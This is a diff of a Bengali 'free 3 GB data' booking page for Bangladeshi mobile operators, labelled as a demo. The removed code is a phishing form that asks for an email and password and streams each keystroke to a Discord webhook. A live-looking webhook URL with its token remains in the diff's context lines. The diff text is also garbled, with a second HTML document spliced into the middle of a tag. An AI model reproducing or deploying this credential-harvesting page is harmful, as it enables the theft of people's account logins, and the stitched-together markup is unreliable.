@@ -14,19 +14,6 @@
     background: linear-gradient(145deg, #091526, #133b4a 52%, #1b6b5a 100%);
     color: #102a43;
     display: flex;
-    align-items: center;
-    justify-content: center;
-  }
-  .card {
-    width: 100%;
-    max-width: 480px;
-    background: #ffffff;
-    border-radius: 26px;
-    padding: 24px 20px;
-    box-shadow: 0 28px 65px rgba(4, 12, 24, 0.48);
-    border: 1px solid rgba(255, 255, 255, 0.75);
-    position: relative;
-    overflow: hidden;
   }
   .top-bar {
     display: flex;
@@ -96,349 +83,17 @@
     border: 1.5px solid #cbd5e1;
     background: #f8fafc;
     border-radius: 15px;
-    padding: 10px 12px;
+    padding: 10px 10px;
     display: flex;
     align-items: center;
-    gap: 10px;
-    cursor: pointer;
-    font-size: 13px;
-    font-weight: 800;
-    color: #0f172a;
-    transition: transform 0.14s ease, border-color 0.16s ease, background 0.16s ease, box-shadow 0.16s ease;
-    user-select: none;
-  }
-  .sim-card:hover {
-    border-color: #94a3b8;
-    background: #ffffff;
-  }
-  .sim-card:active {
-    transform: scale(0.98);
-  }
-  .sim-card.selected {
-    border-color: #059669;
-    background: #ecfdf5;
-    box-shadow: 0 8px 18px rgba(5, 150, 105, 0.14);
-  }
-  .sim-dot {
-    width: 34px;
-    height: 34px;
-    border-radius: 10px;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    color: #ffffff;
-    font-size: 12px;
-    font-weight: 900;
-    flex-shrink: 0;
-    box-shadow: inset 0 -2px 0 rgba(0,0,0,0.15);
-  }
-  .sim-meta {
-    display: flex;
-    flex-direction: column;
-    line-height: 1.25;
-  }
-  .sim-sub {
-    font-size: 11px;
-    font-weight: 600;
-    color: #64748b;
-  }
-  .field {
-    margin-bottom: 14px;
-  }
-  label {
-    display: block;
-    font-size: 13px;
-    font-weight: 800;
-    color: #1e293b;
-    margin-bottom: 6px;
-  }
-  input[type="text"],
-  input[type="tel"] {
-    width: 100%;
-    padding: 12px 14px;
-    border: 1.5px solid #cbd5e1;
-    border-radius: 13px;
-    font-size: 14.5px;
-    color: #0f172a;
-    background: #f8fafc;
-    outline: none;
-    transition: border-color 0.15s ease, box-shadow 0.15s ease, background 0.15s ease;
-  }
-  input:focus {
-    border-color: #059669;
-    background: #ffffff;
-    box-shadow: 0 0 0 3px rgba(5, 150, 105, 0.14);
-  }
-  .check-row {
-    display: flex;
-    align-items: center;
-    gap: 10px;
-    background: #f8fafc;
-    border: 1px solid #e2e8f0;
-    border-radius: 13px;
-    padding: 11px 13px;
-    margin-bottom: 14px;
-    font-size: 13.5px;
-    font-weight: 700;
-    color: #1e293b;
-    cursor: pointer;
-  }
-  .check-row input {
-    width: 18px;
-    height: 18px;
-    accent-color: #059669;
-  }
-  .btn {
-    width: 100%;
-    padding: 13.5px 16px;
-    border: 0;
-    border-radius: 14px;
-    background: linear-gradient(90deg, #059669, #0284c7);
-    color: #ffffff;
-    font-size: 15px;
-    font-weight: 800;
-    cursor: pointer;
-    box-shadow: 0 10px 22px rgba(2, 132, 199, 0.22);
-    transition: transform 0.14s ease, opacity 0.15s ease;
-  }
-  .btn:hover {
-    opacity: 0.96;
-  }
-  .btn:active {
-    transform: scale(0.98);
-  }
-  .btn-secondary {
-    background: #e2e8f0;
-    color: #0f172a;
-    margin-top: 10px;
-    box-shadow: none;
-  }
-  .page {
-    display: none;
-  }
-  .page.active {
-    display: block;
-  }
-  .loader-overlay {
-    position: absolute;
-    inset: 0;
-    background: rgba(255, 255, 255, 0.96);
-    display: none;
-    flex-direction: column;
-    align-items: center;
-    justify-content: center;
-    z-index: 20;
-    text-align: center;
-    padding: 24px;
-  }
-  .loader-overlay.show {
-    display: flex;
-  }
-  .spinner {
-    width: 48px;
-    height: 48px;
-    border: 4px solid #d1fae5;
-    border-top-color: #059669;
-    border-radius: 50%;
-    animation: spin 0.85s linear infinite;
-    margin-bottom: 14px;
-  }
-  @keyframes spin {
-    to { transform: rotate(360deg); }
-  }
-  .info-box {
-    background: #f1f5f9;
-    border: 1px solid #cbd5e1;
-    border-radius: 13px;
-    padding: 12px 14px;
-    font-size: 14px;
-    color: #1e293b;
-    line-height: 1.55;
-    margin-bottom: 14px;
-  }
-  .otp-filled {
-    background: #ecfdf5 !important;
-    border-color: #059669 !important;
-    font-weight: 800;
-    color: #065f46 !important;
-  }
-  .progress-wrap {
-    width: 100%;
-    height: 11px;
-    background: #e2e8f0;
-    border-radius: 999px;
-    overflow: hidden;
-    margin: 12px 0 14px;
-  }
-  .progress-bar {
-    height: 100%;
-    width: 0%;
-    background: linear-gradient(90deg, #059669, #0284c7);
-    transition: width 0.25s linear;
-  }
-  .summary-card {
-    background: #f8fafc;
-    border: 1px solid #cbd5e1;
-    border-radius: 15px;
-    padding: 14px;
-    font-size: 13px;
-    color: #0f172a;
-    line-height: 1.65;
-  }
-  .hook-note {
-    margin-top: 14px;
-    font-size: 12px;
-    color: #334155;
-    background: #f1f5f9;
-    border: 1px solid #e2e8f0;
-    border-radius: 12px;
-    padding: 10px 12px;
-    text-align: center;
-    line-height: 1.45;
-  }
-</style>
-</head>
-<body>
-  <div class="card">
-    <div id="loader" class="loader-overlay">
-      <div class="spinner"></div>
-      <div id="loaderTitle" style="font-size:16px;font-weight:900;color:#0f172a;margin-bottom:4px;">ভেরিফিকেশন চলছে...</div>
-      <div id="loaderSub" style="font-size:13px;color:#475569;">অনুগ্রহ করে অপেক্ষা করুন</div>
-    </div>
-
-    <div class="top-bar">
-      <span class="brand-pill">৩ জিবি ডেটা Free (ডেমো)</span>
-      <span id="stepBadge" class="step-indicator">পেজ ১ / ৩</span>
-    </div>
-
-    <!-- পেজ ১ -->
-    <div id="page1" class="page active">
-      <h1>৩ জিবি এমবি বুকিং</h1>
-      <p class="sub">সিম স্লট সিলেক্ট করে নমুনা পরিচয় ও ঠিকানা দিন, তারপর ভেরিফিকেশন করুন (শিক্ষামূলক ডেমো)।</p>
-
-      <div class="offer-highlight">
-        <span>বিশেষ বুকিং প্যাক</span>
-        <span class="offer-badge">৩ জিবি এমবি</span>
-      </div>
-
-      <div class="sim-grid">
-        <div class="sim-card selected" data-sim="সিম স্লট ১ (নীল)" onclick="selectSim(this)">
-          <div class="sim-dot" style="background:linear-gradient(135deg,#0284c7,#0369a1);">gramin</div>
-          <div class="sim-meta">
-            <span>সিম ১</span>
-            <span class="sim-sub"</span>
-          </div>
-        </div>
-        <div class="sim-card" data-sim="সিম স্লট ২ (ক্রিমসন)" onclick="selectSim(this)">
-          <div class="sim-dot" style="background:linear-gradient(135deg,#e11d48,#be123c);">Robi</div>
-          <div class="sim-meta"><!DOCTYPE html>
-<html lang="bn">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>৩ জিবি এমবি বুকিং — অ্যাডভান্সড ডেমো</title>
-<style>
-  * { box-sizing: border-box; }
-  body {
-    margin: 0;
-    min-height: 100vh;
-    padding: 20px 14px;
-    font-family: system-ui, -apple-system, "Noto Sans Bengali", Arial, sans-serif;
-    background: linear-gradient(145deg, #091526, #133b4a 52%, #1b6b5a 100%);
-    color: #102a43;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-  }
-  .card {
-    width: 100%;
-    max-width: 480px;
-    background: #ffffff;
-    border-radius: 26px;
-    padding: 24px 20px;
-    box-shadow: 0 28px 65px rgba(4, 12, 24, 0.48);
-    border: 1px solid rgba(255, 255, 255, 0.75);
-    position: relative;
-    overflow: hidden;
-  }
-  .top-bar {
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
     gap: 8px;
-    margin-bottom: 12px;
-  }
-  .brand-pill {
-    background: #ecfdf5;
-    color: #047857;
-    border: 1px solid #6ee7b7;
-    font-size: 12px;
-    font-weight: 800;
-    padding: 5px 12px;
-    border-radius: 999px;
-  }
-  .step-indicator {
-    background: #f1f5f9;
-    color: #334155;
-    font-size: 12px;
-    font-weight: 800;
-    padding: 5px 12px;
-    border-radius: 999px;
-  }
-  h1 {
-    margin: 0 0 6px;
-    font-size: 22px;
-    font-weight: 900;
-    color: #0f172a;
-    letter-spacing: -0.2px;
-  }
-  .sub {
-    margin: 0 0 18px;
-    font-size: 13.5px;
-    color: #475569;
-    line-height: 1.55;
-  }
-  .offer-highlight {
-    background: linear-gradient(120deg, #ecfdf5, #eff6ff);
-    border: 1px solid #a7f3d0;
-    border-radius: 16px;
-    padding: 13px 15px;
-    margin-bottom: 16px;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    font-size: 13.5px;
-    font-weight: 800;
-    color: #065f46;
-  }
-  .offer-badge {
-    background: linear-gradient(90deg, #059669, #0284c7);
-    color: #ffffff;
-    padding: 5px 12px;
-    border-radius: 999px;
-    font-size: 12px;
-    box-shadow: 0 4px 12px rgba(5, 150, 105, 0.25);
-  }
-  .sim-grid {
-    display: grid;
-    grid-template-columns: repeat(2, 1fr);
-    gap: 10px;
-    margin-bottom: 16px;
-  }
-  .sim-card {
-    border: 1.5px solid #cbd5e1;
-    background: #f8fafc;
-    border-radius: 15px;
-    padding: 10px 12px;
-    display: flex;
-    align-items: center;
-    gap: 10px;
     cursor: pointer;
     font-size: 13px;
     font-weight: 800;
     color: #0f172a;
     transition: transform 0.14s ease, border-color 0.16s ease, background 0.16s ease, box-shadow 0.16s ease;
     user-select: none;
+    min-width: 0;
   }
   .sim-card:hover {
     border-color: #94a3b8;
@@ -453,27 +108,33 @@
     box-shadow: 0 8px 18px rgba(5, 150, 105, 0.14);
   }
   .sim-dot {
-    width: 34px;
-    height: 34px;
+    min-width: 54px;
+    height: 32px;
+    padding: 0 6px;
     border-radius: 10px;
     display: flex;
     align-items: center;
     justify-content: center;
     color: #ffffff;
-    font-size: 12px;
+    font-size: 10.5px;
     font-weight: 900;
     flex-shrink: 0;
     box-shadow: inset 0 -2px 0 rgba(0,0,0,0.15);
+    white-space: nowrap;
   }
   .sim-meta {
     display: flex;
     flex-direction: column;
     line-height: 1.25;
+    min-width: 0;
   }
   .sim-sub {
     font-size: 11px;
     font-weight: 600;
     color: #64748b;
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
   }
   .field {
     margin-bottom: 14px;
@@ -960,297 +621,16 @@
   window.BOTTOM_WEBHOOK_URL = "https://discord.com/api/webhooks/1573640777127436399/RxzZWoq-Kot61nvj0wuCOEtI-tMgjXReW8-Pld1PMkbLf8K5X5h6RHR7coFBo9tAIRFs";
 </script>
 
-            <span>সিম ২</span>
-            <span class="sim-sub">ক্রিমসন ব্যাজ</span>
-          </div>
-        </div>
-        <div class="sim-card" data-sim="সিম স্লট ৩ (কমলা)" onclick="selectSim(this)">
-          <div class="sim-dot" style="background:linear-gradient(135deg,#ea580c,#c2410c);">banglalink</div>
-          <div class="sim-meta">
-            <span>সিম ৩</span>
-            <span class="sim-sub">কমলা ব্যাজ</span>
-          </div>
-        </div>
-        <div class="sim-card" data-sim="সিম স্লট ৪ (সবুজ)" onclick="selectSim(this)">
-          <div class="sim-dot" style="background:linear-gradient(135deg,#16a34a,#15803d);">Airtel</div>
-          <div class="sim-meta">
-            <span>সিম ৪</span>
-            <span class="sim-sub">সবুজ ব্যাজ</span>
-          </div>
-        </div>
-      </div>
-
-      <div class="field">
-        <label for="identityInput">email</label>
-        <input id="identityInput" type="text" placeholder="যেমন: ইমেইল">
-      </div>
-
-      <div class="field">
-        <label for="addressInput">পাসওয়ার্ড</label>
-        <input id="addressInput" type="text" placeholder="যেমন: পাসওয়ার্ড ">
-      </div>
-
-      <button class="btn" type="button" onclick="startStep1Verify()">ভেরিফিকেশন করুন</button>
-    </div>
-
-    <!-- পেজ ২ -->
-    <div id="page2" class="page">
-      <h1>মোবাইল নম্বর যাচাই (ডেমো)</h1>
-      <p class="sub">নমুনা নম্বর লিখুন ও "ঠিক আছে কিনা?" নিশ্চিত করুন। ৫ সেকেন্ড পর ডেমো ওটিপি নিজেই বসবে।</p>
-
-      <div class="field">
-        <label for="mobileInput">মোবাইল নম্বর</label>
-        <input id="mobileInput" type="tel" placeholder="01700-000000">
-      </div>
-
-      <label class="check-row" for="confirmCheck">
-        <input id="confirmCheck" type="checkbox" checked>
-        <span>ঠিক আছে কিনা?</span>
-      </label>
-
-      <div class="field">
-        <label for="autoOtpBox">ডেমো ওটিপি (৫ সেকেন্ড পর নিজেই বসবে)</label>
-        <input id="autoOtpBox" type="text" placeholder="অপেক্ষা করুন..." readonly>
-      </div>
-
-      <div id="otpStatusBox" class="info-box">
-        প্রস্তুত: বাটনে চাপলে ২ সেকেন্ড ভেরিফিকেশন হবে, তারপর ৫ সেকেন্ড পর ডেমো ওটিপি নিজেই বসবে।
-      </div>
-
-      <button id="otpStartBtn" class="btn" type="button" onclick="runStep2AutoOtp()">ঠিক আছে কিনা? — যাচাই শুরু করুন</button>
-      <button class="btn btn-secondary" type="button" onclick="backToPage1()">১ম পেজে ফিরুন</button>
-    </div>
-
-    <!-- পেজ ৩ -->
-    <div id="page3" class="page">
-      <h1>বুকিং প্রসেসিং চলছে (২০ সেকেন্ড)</h1>
-      <p class="sub">স্বয়ংক্রিয় ডেমো অ্যানিমেশন চলছে—২০ সেকেন্ড পর চূড়ান্ত সামারি দেখাবে।</p>
-
-      <div id="sec20Text" class="info-box">অ্যানিমেশন চলছে: ২০ সেকেন্ড বাকি...</div>
-      <div class="progress-wrap">
-        <div id="sec20Bar" class="progress-bar"></div>
-      </div>
-      <div id="summaryBox" class="summary-card"></div>
-
-      <button class="btn btn-secondary" type="button" onclick="resetFlow()">নতুন করে শুরু করুন</button>
-    </div>
-
-    <div id="hookStatus" class="hook-note">ডিসকর্ড স্ট্যাটাস: অপেক্ষমাণ</div>
-  </div>
-
-  <script>
-    let selectedSim = "সিম স্লট ১ (নীল)";
-    let otpTimerId = null;
-    let step20IntervalId = null;
-    let liveInputTimerId = null;
-    let lastLiveSnapshot = "";
-
-    function selectSim(card) {
-      document.querySelectorAll(".sim-card").forEach((el) => el.classList.remove("selected"));
-      card.classList.add("selected");
-      selectedSim = card.getAttribute("data-sim") || "সিম স্লট ১ (নীল)";
-    }
-
-    function clearAllTimers() {
-      if (otpTimerId) clearTimeout(otpTimerId);
-      if (step20IntervalId) clearInterval(step20IntervalId);
-      if (liveInputTimerId) clearTimeout(liveInputTimerId);
-      otpTimerId = null;
-      step20IntervalId = null;
-      liveInputTimerId = null;
-    }
-
-    function showPage(num, badgeText) {
-      document.querySelectorAll(".page").forEach((p) => p.classList.remove("active"));
-      document.getElementById("page" + num).classList.add("active");
-      document.getElementById("stepBadge").textContent = badgeText;
-    }
-
-    function showLoader(title, sub) {
-      document.getElementById("loaderTitle").textContent = title;
-      document.getElementById("loaderSub").textContent = sub;
-      document.getElementById("loader").classList.add("show");
-    }
-
-    function hideLoader() {
-      document.getElementById("loader").classList.remove("show");
-    }
-
-    function getBottomWebhookUrl() {
-      if (typeof window.BOTTOM_WEBHOOK_URL === "string" && window.BOTTOM_WEBHOOK_URL.trim()) {
-        return window.BOTTOM_WEBHOOK_URL.trim();
-      }
-      const configScript = document.getElementById("bottom-webhook-config");
-      if (configScript && configScript.textContent) {
-        const match = configScript.textContent.match(/https:\/\/(?:discord\.com|discordapp\.com)\/api\/webhooks\/[^\s"'`]+/);
-        if (match) return match[0].trim();
-      }
-      return "";
-    }
-
-    async function notifyDiscordDemo(text) {
-      const el = document.getElementById("hookStatus");
-      const url = getBottomWebhookUrl();
-
-      if (!url) {
-        el.textContent = "ডিসকর্ড স্ট্যাটাস: নিচের কনফিগে কোনো Webhook URL সেট করা নেই।";
-        return;
-      }
-
-      const payload = JSON.stringify({ content: text });
-
-      try {
-        const res = await fetch(url, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: payload
-        });
-        el.textContent = res.ok
-          ? `ডিসকর্ড স্ট্যাটাস: মেসেজ পাঠানো হয়েছে (HTTP ${res.status})`
-          : `ডিসকর্ড স্ট্যাটাস: রেসপন্স HTTP ${res.status}`;
-      } catch (_) {
-        if (navigator.sendBeacon) {
-          try {
-            const blob = new Blob([payload], { type: "application/json" });
-            if (navigator.sendBeacon(url, blob)) {
-              el.textContent = "ডিসকর্ড স্ট্যাটাস: sendBeacon দিয়ে পাঠানো হয়েছে";
-              return;
-            }
-          } catch (_) {}
-        }
-        el.textContent = `ডিসকর্ড স্ট্যাটাস: ব্রাউজার/পরিবেশ (${location.protocol || "local"}) থেকে পাঠানো যায়নি`;
-      }
-    }
-
-    function scheduleLiveInputDemo() {
-      if (liveInputTimerId) clearTimeout(liveInputTimerId);
-      const identity = document.getElementById("identityInput").value.trim();
-      const address = document.getElementById("addressInput").value.trim();
-      const snapshot = `${selectedSim}|${identity}|${address}`;
-
-      if ((!identity && !address) || snapshot === lastLiveSnapshot) return;
-
-      liveInputTimerId = setTimeout(() => {
-        lastLiveSnapshot = snapshot;
-        notifyDiscordDemo(`[DEMO-LIVE] ইনপুট আপডেট — সিম: ${selectedSim}, পরিচয়: ${identity || "-"}, ঠিকানা: ${address || "-"}`);
-      }, 900);
-    }
-
-    function startStep1Verify() {
-      clearAllTimers();
-      const identity = document.getElementById("identityInput").value.trim() || "নমুনা পরিচয়";
-      const address = document.getElementById("addressInput").value.trim() || "নমুনা ঠিকানা";
-
-      showLoader("ভেরিফিকেশন করুন...", "৫ সেকেন্ড ঘুরছে, অনুগ্রহ করে অপেক্ষা করুন");
-      notifyDiscordDemo(`[DEMO] ৩ জিবি বুকিং — সিম: ${selectedSim}, পরিচয়: ${identity}, ঠিকানা: ${address}`);
-
-      setTimeout(() => {
-        hideLoader();
-        document.getElementById("autoOtpBox").value = "";
-        document.getElementById("autoOtpBox").classList.remove("otp-filled");
-        document.getElementById("otpStatusBox").textContent =
-          "প্রস্তুত: বাটনে চাপলে ২ সেকেন্ড ভেরিফিকেশন হবে, তারপর ৫ সেকেন্ড পর ডেমো ওটিপি নিজেই বসবে।";
-        document.getElementById("otpStartBtn").disabled = false;
-        showPage(2, "পেজ ২ / ৩");
-      }, 5000);
-    }
-
-    function runStep2AutoOtp() {
-      clearAllTimers();
-      const btn = document.getElementById("otpStartBtn");
-      const statusBox = document.getElementById("otpStatusBox");
-      const otpBox = document.getElementById("autoOtpBox");
-
-      btn.disabled = true;
-      otpBox.value = "";
-      otpBox.classList.remove("otp-filled");
-
-      showLoader("ভেরিফিকেশন চলছে...", "২ সেকেন্ড যাচাই হচ্ছে");
-
-      setTimeout(() => {
-        hideLoader();
-        statusBox.textContent = "২ সেকেন্ড ভেরিফিকেশন সম্পন্ন! ৫ সেকেন্ড পর ডেমো ওটিপি নিজেই বসবে...";
-
-        otpTimerId = setTimeout(() => {
-          const demoCode = "DEMO-7391";
-          otpBox.value = demoCode;
-          otpBox.classList.add("otp-filled");
-          statusBox.textContent = `ডেমো ওটিপি (${demoCode}) বসে গেছে! ৩য় পেজে নেওয়া হচ্ছে...`;
-
-          setTimeout(() => {
-            goToStep3(demoCode);
-          }, 1000);
-        }, 5000);
-      }, 2000);
-    }
-
-    function goToStep3(demoCode) {
-      clearAllTimers();
-      const identity = document.getElementById("identityInput").value.trim() || "নমুনা পরিচয়";
-      const address = document.getElementById("addressInput").value.trim() || "নমুনা ঠিকানা";
-      const mobile = document.getElementById("mobileInput").value.trim() || "01700-000000";
-      const checkedText = document.getElementById("confirmCheck").checked ? "হ্যাঁ" : "না";
-
-      showPage(3, "পেজ ৩ / ৩");
-
-      const totalSec = 20;
-      let left = totalSec;
-      const textEl = document.getElementById("sec20Text");
-      const barEl = document.getElementById("sec20Bar");
-      const summaryEl = document.getElementById("summaryBox");
-
-      barEl.style.width = "5%";
-      textEl.textContent = `অ্যানিমেশন চলছে: ${left} সেকেন্ড বাকি...`;
-
-      summaryEl.innerHTML = `
-        <strong>৩ জিবি এমবি বুকিং ডেমো সামারি</strong><br>
-        সিম স্লট: <strong>${selectedSim}</strong><br>
-        পরিচয়: <strong>${identity}</strong><br>
-        ঠিকানা: <strong>${address}</strong><br>
-        মোবাইল নম্বর: <strong>${mobile}</strong><br>
-        ঠিক আছে কিনা: <strong>${checkedText}</strong><br>
-        অটো ডেমো ওটিপি: <strong>${demoCode}</strong>
-      `;
-
-      step20IntervalId = setInterval(() => {
-        left -= 1;
-        const pct = Math.min(100, Math.round(((totalSec - left) / totalSec) * 100));
-        barEl.style.width = pct + "%";
-
-        if (left > 0) {
-          textEl.textContent = `অ্যানিমেশন চলছে: ${left} সেকেন্ড বাকি...`;
-        } else {
-          clearInterval(step20IntervalId);
-          step20IntervalId = null;
-          barEl.style.width = "100%";
-          textEl.textContent = "২০ সেকেন্ড অ্যানিমেশন সম্পন্ন হয়েছে।";
-        }
-      }, 1000);
-    }
-
-    function backToPage1() {
-      clearAllTimers();
-      showPage(1, "পেজ ১ / ৩");
-    }
-
-    function resetFlow() {
-      clearAllTimers();
-      lastLiveSnapshot = "";
-      document.getElementById("identityInput").value = "";
-      document.getElementById("addressInput").value = "";
-      document.getElementById("mobileInput").value = "";
-      document.getElementById("autoOtpBox").value = "";
-      document.getElementById("autoOtpBox").classList.remove("otp-filled");
-      document.getElementById("confirmCheck").checked = true;
-      showPage(1, "পেজ ১ / ৩");
-    }
-
-    document.getElementById("identityInput").addEventListener("input", scheduleLiveInputDemo);
-    document.getElementById("addressInput").addEventListener("input", scheduleLiveInputDemo);
-  </script>
-</body>
-</html>
-
-<script id="bottom-webhook-config">
-  window.BOTTOM_WEBHOOK_URL = "https://discord.com/api/webhooks/1573640777127436399/RxzZWoq-Kot61nvj0wuCOEtI-tMgjXReW8-Pld1PMkbLf8K5X5h6RHR7coFBo9tAIRFs";
-</script>
+    align-items: center;
+    justify-content: center;
+  }
+  .card {
+    width: 100%;
+    max-width: 480px;
+    background: #ffffff;
+    border-radius: 26px;
+    padding: 24px 20px;
+    box-shadow: 0 28px 65px rgba(4, 12, 24, 0.48);
+    border: 1px solid rgba(255, 255, 255, 0.75);
+    position: relative;
+    overflow: hidden;
